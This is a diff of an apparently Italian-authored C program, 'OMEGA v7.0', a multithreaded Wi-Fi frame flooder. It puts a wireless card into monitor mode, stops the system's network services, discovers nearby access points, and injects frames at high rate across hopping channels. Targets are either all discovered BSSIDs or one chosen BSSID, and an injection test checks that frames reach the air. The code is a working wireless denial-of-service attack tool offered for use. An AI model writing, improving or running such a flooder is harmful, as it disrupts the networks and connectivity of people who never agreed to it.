+    printf("\x1b[36m══════════════════════════════════════════\x1b[0m\n");
+
+    if (heard > 0) {
+        printf("\x1b[32m[✓] INJECTION FUNZIONANTE — frame rilevati in aria!\x1b[0m\n");
+        return 1;
+    } else if (success > 0) {
+        printf("\x1b[33m[?] send() OK ma nessun frame rilevato.\x1b[0m\n");
+        printf("   Cause possibili:\n");
+        printf("   • Radiotap header incompatibile con chipset\n");
+        printf("   • Canale errato\n");
+        printf("   • La scheda non supporta injection su questo canale\n");
+        return 0;
+    }
+    printf("\x1b[31m[✗] INJECTION FALLITA — send() restituisce errore.\x1b[0m\n");
+    return -1;
+}
+
+// ======================== DISPLAY ========================
+static void *display_thread(void *arg) {
+    (void)arg;
+    unsigned long long prev_attempted = 0;
+    unsigned long long prev_sent = 0;
+    unsigned long long prev_verified = 0;
+    long long last_time = now_ms();
+    unsigned long long peak_pps = 0;
+    char mb[22];
+
+    while (running) {
+        long long now = now_ms();
+        if (now - last_time < 1000) {
+            usleep(100000);
+            continue;
+        }
+
+        unsigned long long d_attempt = g_total_attempted - prev_attempted;
+        unsigned long long d_sent = g_total_sent - prev_sent;
+        unsigned long long pps = d_sent;
+        if (pps > peak_pps) peak_pps = pps;
+
+        printf("\033[2J\033[H");
+        printf("\x1b[36m\x1b[1m"
+               "  ██████╗ ███╗   ███╗███████╗ ██████╗  █████╗ \n"
+               " ██╔═══██╗████╗ ████║██╔════╝██╔════╝ ██╔══██╗\n"
+               " ██║   ██║██╔████╔██║█████╗  ██║  ███╗███████║\n"
+               " ██║   ██║██║╚██╔╝██║██╔══╝  ██║   ██║██╔══██║\n"
+               " ╚██████╔╝██║ ╚═╝ ██║███████╗╚██████╔╝██║  ██║\n"
+               "  ╚═════╝ ╚═╝     ╚═╝╚══════╝ ╚═════╝ ╚═╝  ╚═╝\n\x1b[0m"
+               "\x1b[31m           OMEGA v7.0  —  By Marchy\x1b[0m\n");
+        printf("\x1b[36m═══════════════════════════════════════════\x1b[0m\n");
+        printf("  IF:    \x1b[33m%s\x1b[0m  | Driver: \x1b[33m%s\x1b[0m\n", g_ifname, g_driver_name);
+        printf("  CH:    \x1b[33m%d\x1b[0m/%d  | Thr: \x1b[33m%d\x1b[0m  | Hold: %dms\n",
+               g_current_chan, g_num_channels, g_num_threads, g_hold_ms);
+
+        if (g_targeted) {
+            mac_str(g_target_bssid, mb);
+            printf("  Target:\x1b[35m %s\x1b[0m\n", mb);
+        } else {
+            printf("  Mode:  \x1b[36mBROADCAST\x1b[0m (%d BSSID scoperti)\n", g_num_discovered);
+        }
+
+        printf("\x1b[36m───────────────────────────────────────────\x1b[0m\n");
+        printf("  Tentati:  \x1b[37m%-12llu\x1b[0m  %-8llu/s\n", g_total_attempted, d_attempt);
+        printf("  Inviati:  \x1b[32m%-12llu\x1b[0m  %-8llu/s\n", g_total_sent, d_sent);
+        printf("  Falliti:  \x1b[31m%-12llu\x1b[0m  Peak: \x1b[35m%llu PPS\x1b[0m\n",
+               g_total_errors, peak_pps);
+
+        if (g_verify) {
+            unsigned long long d_ver = g_verified_on_air - prev_verified;
+            printf("  ↓ Aria:   \x1b[34m%-12llu\x1b[0m  (%d/s sample)\n",
+                   g_verified_on_air, (int)d_ver);
+            if (g_verification_fails > 0)
+                printf("  ⚠ \x1b[31m%d verif. fallite\x1b[0m\n", (int)g_verification_fails);
+        }
+
+        printf("  CPU:   \x1b[31m%.1f°C\x1b[0m\n", get_cpu_temp());
+
+        if (g_verify && g_verification_fails >= 5) {
+            printf("\n\x1b[31m[✗] NESSUN FRAME RILEVATO IN ARIA per 5+ campionamenti!\x1b[0m\n");
+            printf("\x1b[33m  Possibili cause:\x1b[0m\n");
+            printf("  • Radiotap incompatibile col chipset (driver: %s)\n", g_driver_name);
+            printf("  • Canale sbagliato per il target\n");
+            printf("  • Usa --test per diagnosi approfondita\n");
+        }
+
+        printf("\x1b[36m═══════════════════════════════════════════\x1b[0m\n");
+        printf("  CTRL+C x1: ferma  |  x2: forza\n");
+        fflush(stdout);
+
+        prev_attempted = g_total_attempted;
+        prev_sent = g_total_sent;
+        prev_verified = g_verified_on_air;
+        last_time = now;
+    }
+    return NULL;
+}
+
+// ======================== SIGNAL ========================
+static void signal_handler(int sig) {
+    (void)sig;
+    g_sigint_count++;
+    if (g_sigint_count >= 2) {
+        printf("\n\x1b[31m[!] USCITA FORZATA.\x1b[0m\n");
+        set_monitor_mode(g_ifname, 0);
+        _exit(1);
+    }
+    running = 0;
+    printf("\n\x1b[33m[*] CTRL+C — Chiusura... (premi ancora per forzare)\x1b[0m\n");
 }
 
 // ======================== MAIN ========================
 int main(int argc, char *argv[]) {
-    check_root();
-    print_banner();
-    
-    char ifname[IFNAMSIZ] = "wlan0";
-    int num_threads = 2;
-    int channel_hold_ms = 1000; 
-    int manual_channel = 0;
-    char bssid_str[32] = {0};
-    
-    // ---- SELEZIONE INTERFACCIA ----
-    if (argc < 2) {
-        printf(CYAN "[*] Interfacce wireless:\n" RESET);
-        FILE *fp = popen("iw dev 2>/dev/null | grep Interface | awk '{print $2}'", "r");
-        if (!fp) { fprintf(stderr, "Errore listing\n"); return 1; }
-        
-        char iflist[10][IFNAMSIZ];
-        int ifcount = 0;
-        while (fgets(iflist[ifcount], IFNAMSIZ, fp) && ifcount < 10) {
-            iflist[ifcount][strcspn(iflist[ifcount], "\n")] = 0;
-            printf("  [%d] %s\n", ifcount + 1, iflist[ifcount]);
-            ifcount++;
-        }
-        pclose(fp);
-        
-        if (ifcount == 0) { fprintf(stderr, RED "[!] Nessuna interfaccia.\n" RESET); return 1; }
-        
-        printf(YELLOW "[?] Scegli (1-%d): " RESET, ifcount);
-        int ch;
-        if (scanf("%d", &ch) != 1 || ch < 1 || ch > ifcount) return 1;
-        strncpy(ifname, iflist[ch - 1], IFNAMSIZ - 1);
-        
-        getchar(); 
-        
-        char input_buf[64];
-        printf(YELLOW "[?] Threads (default 2): " RESET);
-        fgets(input_buf, 63, stdin);
-        if (input_buf[0] != '\n') {
-            int t = atoi(input_buf);
-            if (t > 0 && t <= 16) num_threads = t;
-        }
-        
-        printf(YELLOW "[?] Millisecondi per canale (default 1000): " RESET);
-        fgets(input_buf, 63, stdin);
-        if (input_buf[0] != '\n') {
-            int m = atoi(input_buf);
-            if (m > 100) channel_hold_ms = m;
-        }
-        
-        printf(YELLOW "[?] Canali target (es: '44', '36 40 44', invio per auto-scan): " RESET);
-        fgets(input_buf, 63, stdin);
-        if (input_buf[0] != '\n') {
-            char *token = strtok(input_buf, " ,\n");
-            int temp_c = 0;
-            while (token && temp_c < 100) {
-                int ch = atoi(token);
-                if (ch > 0) {
-                    channels[temp_c++] = ch;
-                }
-                token = strtok(NULL, " ,\n");
-            }
-            if (temp_c > 0) {
-                manual_channel = 1;
-                num_channels = temp_c;
-                printf(GREEN "[+] Canali bloccati su: ");
-                for(int i=0; i<num_channels; i++) printf("%d ", channels[i]);
-                printf("\n" RESET);
-            }
-        }
-        
-        // BSSID
-        printf(YELLOW "[?] BSSID target (invio per broadcast): " RESET);
-        fgets(bssid_str, 31, stdin);
-        bssid_str[strcspn(bssid_str, "\n")] = 0;
-        if (strlen(bssid_str) > 10 && strstr(bssid_str, ":")) {
-            targeted = 1;
-            parse_mac(bssid_str, target_bssid);
-        }
-    } else {
-        strncpy(ifname, argv[1], IFNAMSIZ - 1);
-        if (argc >= 3 && strstr(argv[2], ":")) {
-            targeted = 1;
-            parse_mac(argv[2], target_bssid);
-        } else if (argc >= 3) {
-            num_threads = atoi(argv[2]);
-        }
-        if (argc >= 4 && !targeted && strstr(argv[3], ":")) {
-            targeted = 1;
-            parse_mac(argv[3], target_bssid);
-        }
-        if (argc >= 5) channel_hold_ms = atoi(argv[4]);
-    }
-    
-    if (!interface_exists(ifname)) {
-        fprintf(stderr, RED "[!] %s non esiste.\n" RESET, ifname);
+    if (getuid() != 0) {
+        fprintf(stderr, "\x1b[31m[!] SERVE ROOT.\x1b[0m\n");
         return 1;
     }
-    
-    signal(SIGINT, signal_handler);
-    srand(time(NULL) ^ getpid());
-    
-    printf(CYAN "[*] Setup %s...\n" RESET, ifname);
-    
-    char cmd[256];
-    snprintf(cmd, sizeof(cmd), "ip link set %s down 2>/dev/null; iw dev %s set type managed 2>/dev/null; ip link set %s up 2>/dev/null", ifname, ifname, ifname);
-    system(cmd);
-    usleep(300000); 
-    
 
-    if (!targeted && manual_channel == 0) {
-        printf(CYAN "[*] Lettura reti attive da NetworkManager...\n" RESET);
-        FILE *fp = popen("nmcli -f BSSID,CHAN dev wifi 2>/dev/null | tail -n +2", "r");
-        if (fp) {
-            int temp_channels[100];
-            int temp_count = 0;
-            char line[256];
-            while (fgets(line, sizeof(line), fp)) {
-                char bssid_str[32];
-                int ch;
-                if (sscanf(line, "%17s %d", bssid_str, &ch) == 2) {
-                    if (ch > 0 && temp_count < 100) {
-                        int dup = 0;
-                        for (int i=0; i<temp_count; i++) if (temp_channels[i] == ch) dup = 1;
-                        if (!dup) temp_channels[temp_count++] = ch;
-                    }
-                    if (num_discovered_bssids < 100) {
-                        parse_mac(bssid_str, discovered_bssids[num_discovered_bssids++]);
-                    }
-                }
+    int test_only = 0;
+    g_num_threads = 4;
+    g_hold_ms = 1000;
+    char *bssid_str = NULL;
+
+    for (int i = 1; i < argc; i++) {
+        if (strcmp(argv[i], "--test") == 0) test_only = 1;
+        else if (strcmp(argv[i], "--no-verify") == 0) g_verify = 0;
+        else if (strncmp(argv[i], "--bssid=", 8) == 0) bssid_str = argv[i] + 8;
+        else if (strncmp(argv[i], "--threads=", 10) == 0) g_num_threads = atoi(argv[i] + 10);
+        else if (strncmp(argv[i], "--hold=", 7) == 0) g_hold_ms = atoi(argv[i] + 7);
+        else if (strncmp(argv[i], "--channels=", 11) == 0) {
+            char *tok = strtok(argv[i] + 11, " ,");
+            int tc = 0;
+            while (tok && tc < MAX_CHANNELS) {
+                int c = atoi(tok);
+                if (c > 0) g_channels[tc++] = c;
+                tok = strtok(NULL, " ,");
             }
-            pclose(fp);
-            
-            if (temp_count > 0) {
-                int fallback_5g[] = {36, 40, 44, 48, 149};
-                for(int i=0; i<5; i++) {
-                    int dup = 0;
-                    for (int j=0; j<temp_count; j++) if(temp_channels[j] == fallback_5g[i]) dup = 1;
-                    if(!dup && temp_count < 100) temp_channels[temp_count++] = fallback_5g[i];
-                }
-                
-                num_channels = temp_count;
-                memcpy(channels, temp_channels, temp_count * sizeof(int));
-                printf(GREEN "[+] Trovati %d canali attivi (inclusi fallback 5GHz): ", temp_count);
-                for(int i=0; i<temp_count; i++) printf("%d ", channels[i]);
-                printf("\n" RESET);
-            } else {
-                printf(YELLOW "[!] Nessuna rete in cache. Uso la lista canali di default.\n" RESET);
-            }
+            if (tc > 0) g_num_channels = tc;
+        }
+        else if (argv[i][0] != '-') {
+            if (!g_ifname[0]) strncpy(g_ifname, argv[i], IFNAMSIZ - 1);
+            else if (!bssid_str && strchr(argv[i], ':')) bssid_str = argv[i];
         }
     }
-    
-    // Stop servizi che interferiscono con Monitor Mode
-    system("systemctl stop NetworkManager wpa_supplicant 2>/dev/null");
-    
-    printf(YELLOW "[*] Configurazione Monitor Mode...\n" RESET);
-    snprintf(cmd, sizeof(cmd), "ip link set %s down", ifname); system(cmd);
-    snprintf(cmd, sizeof(cmd), "iw dev %s set type monitor", ifname); 
-    if (system(cmd) != 0) {
-        printf(RED "[!] ERRORE: 'iw dev set type monitor' fallito.\nLa scheda è in uso (es. wpa_supplicant) o non supporta la monitor mode!\n" RESET);
+
+    printf("\033[2J\033[H");
+    printf("\x1b[36m\x1b[1m"
+           "  ██████╗ ███╗   ███╗███████╗ ██████╗  █████╗ \n"
+           " ██╔═══██╗████╗ ████║██╔════╝██╔════╝ ██╔══██╗\n"
+           " ██║   ██║██╔████╔██║█████╗  ██║  ███╗███████║\n"
+           " ██║   ██║██║╚██╔╝██║██╔══╝  ██║   ██║██╔══██║\n"
+           " ╚██████╔╝██║ ╚═╝ ██║███████╗╚██████╔╝██║  ██║\n"
+           "  ╚═════╝ ╚═╝     ╚═╝╚══════╝ ╚═════╝ ╚═╝  ╚═╝\n\x1b[0m"
+           "\x1b[31m           OMEGA v7.0  —  By Marchy\x1b[0m\n\n");
+
+    // --- Interface ---
+    if (!g_ifname[0]) {
+        printf("\x1b[36m[*] Interfacce:\x1b[0m\n");
+        FILE *fp = popen("iw dev 2>/dev/null | grep Interface | awk '{print $2}'", "r");
+        if (!fp) die("iw dev");
+        char list[10][IFNAMSIZ];
+        int count = 0;
+        while (fgets(list[count], IFNAMSIZ, fp) && count < 10) {
+            list[count][strcspn(list[count], "\n")] = 0;
+            printf("  \x1b[33m[%d]\x1b[0m %s\n", count + 1, list[count]);
+            count++;
+        }
+        pclose(fp);
+        if (count == 0) die("Nessuna interfaccia wireless");
+        printf("\x1b[33m[?] Scegli (1-%d): \x1b[0m", count);
+        int ch; scanf("%d", &ch); getchar();
+        if (ch < 1 || ch > count) return 1;
+        strncpy(g_ifname, list[ch - 1], IFNAMSIZ - 1);
+
+        char buf[64];
+        printf("\x1b[33m[?] Threads (default %d): \x1b[0m", g_num_threads);
+        fgets(buf, 63, stdin);
+        if (buf[0] != '\n') { int t = atoi(buf); if (t > 0 && t <= MAX_THREADS) g_num_threads = t; }
+
+        printf("\x1b[33m[?] Canali (invio=auto, es: 1 6 11): \x1b[0m");
+        fgets(buf, 63, stdin);
+        if (buf[0] != '\n') {
+            char *tok = strtok(buf, " ,\n");
+            int tc = 0;
+            while (tok && tc < MAX_CHANNELS) { int c = atoi(tok); if (c > 0) g_channels[tc++] = c; tok = strtok(NULL, " ,\n"); }
+            if (tc > 0) { g_num_channels = tc; printf("\x1b[32m[+] Canali: "); for(int i=0;i<tc;i++) printf("%d ", g_channels[i]); printf("\x1b[0m\n"); }
+        }
+
+        printf("\x1b[33m[?] BSSID target (invio=broadcast): \x1b[0m");
+        fgets(buf, 63, stdin);
+        buf[strcspn(buf, "\n")] = 0;
+        if (strlen(buf) > 10 && strchr(buf, ':')) bssid_str = strdup(buf);
     }
-    snprintf(cmd, sizeof(cmd), "ip link set %s up", ifname); system(cmd);
-    usleep(500000);
-    
-    system("iw reg set US 2>/dev/null");
-    snprintf(cmd, sizeof(cmd), "iw dev %s set power_save off 2>/dev/null", ifname);
-    system(cmd);
-    
+
+    if (!iface_exists(g_ifname)) die("Interfaccia non trovata");
+
+    if (bssid_str) { g_targeted = 1; parse_mac(bssid_str, g_target_bssid); }
+
+    const char *driver = detect_driver(g_ifname);
+    strncpy(g_driver_name, driver, sizeof(g_driver_name) - 1);
+    init_radiotap(driver);
+    build_frames();
+
+    int tmp_sock = socket(AF_PACKET, SOCK_RAW, htons(ETH_P_ALL));
+    struct ifreq ifr;
+    memset(&ifr, 0, sizeof(ifr));
+    strncpy(ifr.ifr_name, g_ifname, IFNAMSIZ);
+    if (ioctl(tmp_sock, SIOCGIFINDEX, &ifr) < 0) die("ifindex");
+    g_ifindex = ifr.ifr_ifindex;
+    close(tmp_sock);
+
+    printf("\x1b[33m[*] Fermo NetworkManager/wpa_supplicant...\x1b[0m\n");
+    safe_cmd("systemctl stop NetworkManager wpa_supplicant 2>/dev/null");
+
+    printf("\x1b[33m[*] Monitor mode su %s...\x1b[0m\n", g_ifname);
+    set_monitor_mode(g_ifname, 1);
+    safe_cmd("iw reg set US 2>/dev/null");
+    safe_cmd("iw dev %s set power_save off 2>/dev/null", g_ifname);
+
+    if (g_num_channels == 0) {
+        printf("\x1b[36m[*] Scansione canali...\x1b[0m\n");
+        discover_bssids();
+        printf("\x1b[32m[+] %d BSSID su %d canali\x1b[0m\n", g_num_discovered, g_num_channels);
+    }
+
+    if (g_targeted) { char mb2[22]; mac_str(g_target_bssid, mb2); printf("\x1b[35m[!] TARGET: %s\x1b[0m\n", mb2); }
+
+    printf("\x1b[36m[*] Threads: %d  |  Hold: %dms  |  Canali: %d  |  Driver: %s\x1b[0m\n",
+           g_num_threads, g_hold_ms, g_num_channels, g_driver_name);
+
+    if (test_only) {
+        int r = run_injection_test(g_ifname);
+        set_monitor_mode(g_ifname, 0);
+        return r >= 0 ? 0 : 1;
+    }
+
+    signal(SIGINT, signal_handler);
+    signal(SIGTERM, signal_handler);
+
     struct sched_param sp;
     sp.sched_priority = sched_get_priority_max(SCHED_FIFO);
     sched_setscheduler(0, SCHED_FIFO, &sp);
     setpriority(PRIO_PROCESS, 0, -20);
     mlockall(MCL_CURRENT | MCL_FUTURE);
-    
-    strncpy(ifname_global, ifname, IFNAMSIZ - 1);
 
-    int temp_sock = socket(AF_PACKET, SOCK_RAW, htons(ETH_P_ALL));
-    struct ifreq ifr;
-    memset(&ifr, 0, sizeof(ifr));
-    strncpy(ifr.ifr_name, ifname, IFNAMSIZ);
-    ioctl(temp_sock, SIOCGIFINDEX, &ifr);
-    global_ifindex = ifr.ifr_ifindex;
-    close(temp_sock);
-    
-    // Log
-    log_fp = fopen("omega_flooder.log", "a");
-    if (log_fp) {
+    g_log = fopen("omega_flooder.log", "a");
+    if (g_log) {
         time_t t = time(NULL);
-        fprintf(log_fp, "\n=== OMEGA v6.0: %s", ctime(&t));
-        fprintf(log_fp, "IF: %s | Threads: %d | Target: %s | Hold: %dms\n",
-                ifname, num_threads, targeted ? "SPECIFICO" : "BROADCAST", channel_hold_ms);
+        fprintf(g_log, "\n=== OMEGA v7: %s", ctime(&t));
+        fprintf(g_log, "IF: %s | Driver: %s | Threads: %d | Target: %s | Hold: %dms\n",
+                g_ifname, g_driver_name, g_num_threads,
+                g_targeted ? "SPECIFICO" : "BROADCAST", g_hold_ms);
     }
-    
-    // ---- STATS ----
-    printf(GREEN BOLD "\n[+] OMEGA ATTIVO su %s [%d threads]\n" RESET, ifname, num_threads);
-    if (targeted)
-        printf(MAGENTA "[!] TARGET: %02x:%02x:%02x:%02x:%02x:%02x\n" RESET,
-               target_bssid[0], target_bssid[1], target_bssid[2],
-               target_bssid[3], target_bssid[4], target_bssid[5]);
-    printf(CYAN "[*] Canali: %d | Stay: %dms per canale\n" RESET, num_channels, channel_hold_ms);
-    printf("------------------------------------------------\n");
-    
-    // ---- AVVIA THREAD ----
-    int nthreads = (num_threads > 16) ? 16 : num_threads;
-    pthread_t threads[16];
-    int tids[16];
-    for (int t = 0; t < nthreads; t++) {
-        tids[t] = t;
-        pthread_create(&threads[t], NULL, flood_thread, &tids[t]);
+
+    pthread_t vthread;
+    if (g_verify) pthread_create(&vthread, NULL, verification_thread, NULL);
+
+    pthread_t dthread;
+    pthread_create(&dthread, NULL, display_thread, NULL);
+
+    pthread_t threads[MAX_THREADS];
+    thread_ctx_t ctxs[MAX_THREADS];
+    int n = (g_num_threads > MAX_THREADS) ? MAX_THREADS : g_num_threads;
+    for (int t = 0; t < n; t++) {
+        ctxs[t].tid = t;
+        ctxs[t].local_attempted = 0;
+        ctxs[t].local_sent = 0;
+        ctxs[t].local_errors = 0;
+        pthread_create(&threads[t], NULL, flood_thread, &ctxs[t]);
     }
-    
-    // ---- MAIN LOOP:  ----
+
     int c_idx = 0;
-    unsigned long long last_total = 0;
-    long long last_time = current_time_ms();
-    unsigned long long peak_pps = 0;
-    current_chan = channels[0];
-    
-    // primo canale
-    set_channel_iw(ifname, current_chan);
-    usleep(200000); // Aspetta che la scheda si sincronizzi
-    long long start = current_time_ms();
-    
-    while (running) {
-        long long now = current_time_ms();
+    g_current_chan = g_channels[0];
+    set_channel(g_ifname, g_current_chan);
+    usleep(150000);
+    long long start = now_ms();
 
-        if ((now - start) >= channel_hold_ms) {
-            hopping = 1;      
-            usleep(15000);    
-            
+    while (running) {
+        long long now = now_ms();
+        if ((now - start) >= g_hold_ms) {
+            g_hopping = 1;
+            usleep(10000);
             c_idx++;
-            current_chan = channels[c_idx % num_channels];
-            set_channel_iw(ifname, current_chan);
-            
-            usleep(20000);    
-            start = current_time_ms();
-            hopping = 0;      
+            g_current_chan = g_channels[c_idx % g_num_channels];
+            set_channel(g_ifname, g_current_chan);
+            usleep(50000);
+            start = now_ms();
+            g_hopping = 0;
         }
-        
-        if (now - last_time >= 1000) {
-            unsigned long long diff = global_total - last_total;
-            double pps = (double)diff;
-            if (pps > peak_pps && pps < 100000000) peak_pps = (unsigned long long)pps;
-            float temp = get_cpu_temperature();
-            
-            printf("\r" BOLD BLUE "[*]" RESET
-                   " CH:" YELLOW "%-3d" RESET
-                   " | PKTS:" CYAN "%-8llu" RESET
-                   " | PPS:" GREEN "%-7llu" RESET
-                   " | PEAK:" MAGENTA "%-7llu" RESET
-                   " | CPU:" RED "%.1f°C" RESET
-                   " | " BOLD RED "%dTHR" RESET "   ",
-                   current_chan, global_total, (unsigned long long)pps, peak_pps, temp, nthreads);
-            fflush(stdout);
-            
-            if (log_fp)
-                fprintf(log_fp, "[%lld] CH:%d PKTS:%llu PPS:%llu\n",
-                        now/1000, current_chan, global_total, (unsigned long long)pps);
-            
-            last_total = global_total;
-            last_time = now;
+
+        unsigned long long tot_a = 0, tot_s = 0, tot_e = 0;
+        for (int t = 0; t < n; t++) {
+            tot_a += ctxs[t].local_attempted;
+            tot_s += ctxs[t].local_sent;
+            tot_e += ctxs[t].local_errors;
         }
+        static unsigned long long last_a = 0, last_s = 0, last_e = 0;
+        if (tot_a > last_a) g_total_attempted += (tot_a - last_a);
+        if (tot_s > last_s) g_total_sent += (tot_s - last_s);
+        if (tot_e > last_e) g_total_errors += (tot_e - last_e);
+        last_a = tot_a;
+        last_s = tot_s;
+        last_e = tot_e;
+
+        usleep(50000);
     }
-    
-    // ---- CLEANUP ----
-    printf(YELLOW "\n[*] Cleanup e ripristino in corso (ATTENDERE)...\n" RESET);
+
+    printf("\n\x1b[33m[*] Cleanup...\x1b[0m\n");
     running = 0;
-    
-    
-    if (log_fp) {
+    usleep(500000);
+    for (int t = 0; t < n; t++) pthread_join(threads[t], NULL);
+    if (g_verify) pthread_join(vthread, NULL);
+    pthread_join(dthread, NULL);
+
+    printf("\x1b[36m══════════════════ STATS FINALI ══════════════\x1b[0m\n");
+    printf("  Tentati:      \x1b[37m%llu\x1b[0m\n", g_total_attempted);
+    printf("  Inviati (OK): \x1b[32m%llu\x1b[0m\n", g_total_sent);
+    printf("  Falliti:      \x1b[31m%llu\x1b[0m\n", g_total_errors);
+    if (g_verify) printf("  Verificati aria: \x1b[34m%llu\x1b[0m\n", g_verified_on_air);
+    printf("  Peak PPS:     \x1b[35m%llu\x1b[0m\n", g_peak_pps);
+    printf("\x1b[36m═══════════════════════════════════════════════\x1b[0m\n");
+
+    if (g_log) {
         time_t t = time(NULL);
-        fprintf(log_fp, "=== FINE: %s", ctime(&t));
-        fprintf(log_fp, "Totale: %llu | Peak: %llu\n", global_total, peak_pps);
-        fclose(log_fp);
+        fprintf(g_log, "=== FINE: %s", ctime(&t));
+        fprintf(g_log, "Tentati: %llu | Inviati: %llu | Falliti: %llu | Verificati: %llu\n",
+                g_total_attempted, g_total_sent, g_total_errors, g_verified_on_air);
+        fclose(g_log);
     }
-    
-    snprintf(cmd, sizeof(cmd),
-             "ip link set %s down 2>/dev/null; "
-             "iw dev %s set type managed 2>/dev/null; "
-             "ip link set %s up 2>/dev/null",
-             ifname, ifname, ifname);
-    system(cmd);
-    system("systemctl start NetworkManager 2>/dev/null");
-    
-    printf(GREEN BOLD "\n[+] FINE. PKTS: %llu | PEAK PPS: %llu\n" RESET, global_total, peak_pps);
-    
+
+    set_monitor_mode(g_ifname, 0);
+    printf("\x1b[32m[✓] Fatto.\x1b[0m\n");
     return 0;
 }
